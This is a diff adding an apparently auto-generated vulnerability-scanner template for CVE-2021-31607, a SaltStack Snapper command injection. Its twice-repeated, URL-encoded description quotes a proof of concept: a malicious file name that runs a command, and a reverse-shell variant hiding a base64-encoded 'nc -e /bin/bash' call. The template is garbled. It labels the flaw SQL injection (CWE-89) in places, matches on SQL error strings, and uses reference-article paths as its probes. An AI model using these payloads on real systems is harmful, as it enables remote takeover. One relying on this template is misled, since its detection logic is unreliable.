@@ -1,0 +1,130 @@
+Id:
+VulnIde: 'vuln-Tss-5144'
+Name: 'SaltStack-命令注入漏洞（CVE-2021-31607）'
+CVEId: 'CVE-2021-31607'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/saltstack-snapper-minion-privledge-escaltion/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/vulnerability/detail/97347'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】SaltStack-命令注入漏洞（CVE-2021-31607）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ESaltStack-命令注入漏洞（CVE-2021-31607）%3C/h1%3E
+  %3Cp%3E在SaltStack的Snapper模块中存在命令注入漏洞，当master请求minion的diff时，minion会使用popen执行file命令判断目录下文件是否为文本文件，将文件名作为参数传递给file，当文件名包含恶意命令时可能导致命令注入漏洞，导致系统执行恶意命令。%3C/p%3E
+  %3Cp%3E利用条件：%3C/p%3E
+  %3Col%3E
+  %3Cli%3Emaster开启Snapper.diff模块%3C/li%3E
+  %3Cli%3Eminion内存在有恶意文件名的文件%3C/li%3E
+  %3C/ol%3E
+  %3Cp%3E影响版本：%3C/p%3E
+  %3Cp%3Esaltstack 2016.9 到3002.6%3C/p%3E
+  %3Cp%3EPoC：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eecho hi > '$(touch HACKED).txt'
+  反弹shell：
+  echo hi > '$(echo bmMgLWUgL2Jpbi9iYXNoIDEyNy4wLjAuMSA0NDQ0|base64 -d|sh -i).txt'
+  %3C/pre%3E
+  %3Cp%3Eref：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E%3Ca href="https://sec.stealthcopter.com/saltstack-snapper-minion-privledge-escaltion/"%3Ehttps://sec.stealthcopter.com/saltstack-snapper-minion-privledge-escaltion/%3C/a%3E%3C/li%3E
+  %3Cli%3E%3Ca href="https://nvd.nist.gov/vuln/detail/CVE-2021-31607"%3Ehttps://nvd.nist.gov/vuln/detail/CVE-2021-31607%3C/a%3E%3C/li%3E
+  %3Cli%3E%3Ca href="https://nox.qianxin.com/vulnerability/detail/97347"%3Ehttps://nox.qianxin.com/vulnerability/detail/97347%3C/a%3E%3C/li%3E
+  %3C/ul%3E
+  %3Cblockquote%3E
+  %3Cp%3E原文: %3Ca href="https://www.yuque.com/lemonlove7/wiki/gnk54hdsmfn64dqm"%3Ehttps://www.yuque.com
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-7349）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107349
+  https://nvd.nist.gov/vuln/detail/CVE-2021-31607
+  https://nvd.nist.gov/vuln/detail/CVE-2021-31607%3C/a%3E%3C/li%3E
+  https://www.yuque.com/lemonlove7/wiki/gnk54hdsmfn64dqm
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: SaltStack-命令注入漏洞（CVE-2021-31607）
+    Description: |
+      【语料描述】SaltStack-命令注入漏洞（CVE-2021-31607）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ESaltStack-命令注入漏洞（CVE-2021-31607）%3C/h1%3E
+      %3Cp%3E在SaltStack的Snapper模块中存在命令注入漏洞，当master请求minion的diff时，minion会使用popen执行file命令判断目录下文件是否为文本文件，将文件名作为参数传递给file，当文件名包含恶意命令时可能导致命令注入漏洞，导致系统执行恶意命令。%3C/p%3E
+      %3Cp%3E利用条件：%3C/p%3E
+      %3Col%3E
+      %3Cli%3Emaster开启Snapper.diff模块%3C/li%3E
+      %3Cli%3Eminion内存在有恶意文件名的文件%3C/li%3E
+      %3C/ol%3E
+      %3Cp%3E影响版本：%3C/p%3E
+      %3Cp%3Esaltstack 2016.9 到3002.6%3C/p%3E
+      %3Cp%3EPoC：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eecho hi > '$(touch HACKED).txt'
+      反弹shell：
+      echo hi > '$(echo bmMgLWUgL2Jpbi9iYXNoIDEyNy4wLjAuMSA0NDQ0|base64 -d|sh -i).txt'
+      %3C/pre%3E
+      %3Cp%3Eref：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E%3Ca href="https://sec.stealthcopter.com/saltstack-snapper-minion-privledge-escaltion/"%3Ehttps://sec.stealthcopter.com/saltstack-snapper-minion-privledge-escaltion/%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://nvd.nist.gov/vuln/detail/CVE-2021-31607"%3Ehttps://nvd.nist.gov/vuln/detail/CVE-2021-31607%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://nox.qianxin.com/vulnerability/detail/97347"%3Ehttps://nox.qianxin.com/vulnerability/detail/97347%3C/a%3E%3C/li%3E
+      %3C/ul%3E
+      %3Cblockquote%3E
+      %3Cp%3E原文: %3Ca href="https://www.yuque.com/lemonlove7/wiki/gnk54hdsmfn64dqm"%3Ehttps://www.yuque.com
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-7349）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-7349)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-7349). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
